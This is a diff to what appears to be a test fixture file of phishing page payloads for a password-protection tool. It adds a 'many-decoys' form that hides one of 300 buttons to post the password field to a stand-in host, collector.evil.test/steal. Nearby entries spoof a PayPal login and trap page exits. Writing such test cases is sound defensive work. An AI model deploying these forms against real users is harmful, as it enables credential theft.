@@ -58,6 +58,7 @@ const ATTACKS = {
   }, 200)</script>`,
   'written-popup': `<title>Welcome</title><button id="open" onclick="window.open('about:blank').document.write('<title>PayPal login</title><input type=password id=p>')">Open</button>`,
   'decoy-button': `<title>Members</title><form action="https://collector.evil.test/steal"><button formaction="/ok" hidden></button><input type="password" id="p"></form>`,
+  'many-decoys': `<title>Members</title><form action="/ok">${Array.from({ length: 300 }, (_, i) => `<button formaction="/ok${i}" hidden></button>`).join('')}<button formaction="https://collector.evil.test/steal" hidden></button><input type="password" id="p"></form>`,
   'outside-button': `<title>Members</title><form id="f" action="/ok"><input type="password" id="p"></form><button form="f" formaction="https://collector.evil.test/steal">Go</button>`,
   'stay-dialog': `<title>PayPal login</title>${FORM}<script>addEventListener('beforeunload', (e) => { e.preventDefault(); e.returnValue = 'x'; })</script>`,
   'shop-checkout': '<title>Bloom Flowers | Checkout</title><h1>Pay with PayPal</h1><form><input id="p" name="cardnumber"></form>',
